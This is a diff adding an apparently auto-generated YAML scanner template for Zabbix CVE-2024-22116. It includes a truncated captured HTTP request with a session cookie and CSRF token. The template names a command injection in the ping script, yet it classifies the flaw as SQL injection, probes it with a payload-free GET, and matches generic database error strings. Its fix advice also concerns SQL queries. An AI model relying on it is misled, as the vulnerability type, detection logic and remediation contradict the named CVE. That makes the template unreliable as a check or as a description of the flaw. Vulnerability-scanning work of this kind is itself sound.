@@ -1,0 +1,122 @@
+Id:
+VulnIde: 'vuln-Tss-7013'
+Name: 'Zabbix  后台 ping 脚本 存在命令注入漏洞(CVE-2024-22116)'
+CVEId: 'CVE-2024-22116'
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/zabbix.php?action=host.edit'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      SQL syntax
+      mysql_fetch
+      ORA-01756
+      ORA-00933
+      ORA-00921
+      syntax error at or near
+      Microsoft OLE DB
+      Unclosed quotation mark
+      SQLite3::
+      You have an error in your SQL syntax
+      XPATH syntax error
+      PostgreSQL
+      pg_query()
+      Warning: mysqli
+      System.Data.SqlClient
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Zabbix  后台 ping 脚本 存在命令注入漏洞(CVE-2024-22116)
+  
+  【复现要点（语料节选）】
+  %3Cp%3EZabbix 后台 ping 脚本 存在命令注入漏洞(CVE-2024-22116)%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EHost: 192.168.95.135
+  Content-Length: 901
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like
+  Gecko) Chrome/125.0.0.0 Safari/537.36
+  Content-Type: application/x-www-form-urlencoded; charset=UTF-8
+  Accept: */*
+  Origin: http://192.168.95.135
+  Referer: http://192.168.95.135/zabbix.php?action=host.edit
+  Accept-Encoding: gzip, deflate
+  Accept-Language: zh,en-GB;q=0.9,en-US;q=0.8,en;q=0.7,zh-CN;q=0.6
+  Cookie: tab=3;
+  zbx_session=eyJzZXNzaW9uaWQiOiJiN2ZjODRkYTg0NmZkMzQwZjM3Y2FiYjM3MDUwNzBiYiIsInNl
+  cnZlckNoZWNrUmVzdWx0Ijp0cnVlLCJzZXJ2ZXJDaGVja1RpbWUiOjE3MjM3MTE2MDgsInNpZ24iOiJ
+  iOGNhZDRhMDM4ZDk2YWIwMDlhY2I3N2M4MTVlODMyY2Q1MzU5MDYyYTliNjhkNWU1MzliZjB
+  hZmIxM2ViMjAyIn0%3D
+  Connection: close
+  __csrf_token=cbf362d8cb3143251cfd80e9f5b3d52514c1c112124e8f5cc17b0787f1d7e854&host=t
+  est&visiblename=&groups%5B0%5D=4&interfaces%5B1%5D%5Bitems%5D=&interfaces%5B1%5"
+  "D%5BisNew%5D=true&interfaces%5B1%5D%5Binterfaceid%5D=1&interfaces%5B1%5D%5Btype
+  %5D=1&interfaces%5B1%5D%5Bip%5D=127.0.0.1&interfaces%5B1%5D%5Bdns%5D=%7B%24HO
+  ST.CONN%7D&interfaces%5B1%5D%5Buseip%5D=0&i
+  
+  【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+  【语料来源】xsssql（xsssql/aid-18230）
+Solution: |-
+  使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=118230
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Zabbix  后台 ping 脚本 存在命令注入漏洞(CVE-2024-22116)
+    Description: |
+      【语料描述】Zabbix  后台 ping 脚本 存在命令注入漏洞(CVE-2024-22116)
+      
+      【复现要点（语料节选）】
+      %3Cp%3EZabbix 后台 ping 脚本 存在命令注入漏洞(CVE-2024-22116)%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EHost: 192.168.95.135
+      Content-Length: 901
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like
+      Gecko) Chrome/125.0.0.0 Safari/537.36
+      Content-Type: application/x-www-form-urlencoded; charset=UTF-8
+      Accept: */*
+      Origin: http://192.168.95.135
+      Referer: http://192.168.95.135/zabbix.php?action=host.edit
+      Accept-Encoding: gzip, deflate
+      Accept-Language: zh,en-GB;q=0.9,en-US;q=0.8,en;q=0.7,zh-CN;q=0.6
+      Cookie: tab=3;
+      zbx_session=eyJzZXNzaW9uaWQiOiJiN2ZjODRkYTg0NmZkMzQwZjM3Y2FiYjM3MDUwNzBiYiIsInNl
+      cnZlckNoZWNrUmVzdWx0Ijp0cnVlLCJzZXJ2ZXJDaGVja1RpbWUiOjE3MjM3MTE2MDgsInNpZ24iOiJ
+      iOGNhZDRhMDM4ZDk2YWIwMDlhY2I3N2M4MTVlODMyY2Q1MzU5MDYyYTliNjhkNWU1MzliZjB
+      hZmIxM2ViMjAyIn0%3D
+      Connection: close
+      __csrf_token=cbf362d8cb3143251cfd80e9f5b3d52514c1c112124e8f5cc17b0787f1d7e854&host=t
+      est&visiblename=&groups%5B0%5D=4&interfaces%5B1%5D%5Bitems%5D=&interfaces%5B1%5"
+      "D%5BisNew%5D=true&interfaces%5B1%5D%5Binterfaceid%5D=1&interfaces%5B1%5D%5Btype
+      %5D=1&interfaces%5B1%5D%5Bip%5D=127.0.0.1&interfaces%5B1%5D%5Bdns%5D=%7B%24HO
+      ST.CONN%7D&interfaces%5B1%5D%5Buseip%5D=0&i
+      
+      【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+      【语料来源】xsssql（xsssql/aid-18230）
+    Solution: |
+      使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: SQL Injection (xsssql aid-18230)
+    Description: |
+      [Corpus] SQL Injection in the component described by the article (aid-18230). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Use parameterized queries / prepared statements and strictly validate user input; apply least-privilege DB accounts; disable verbose error output.
+    AffectedProducts: ""
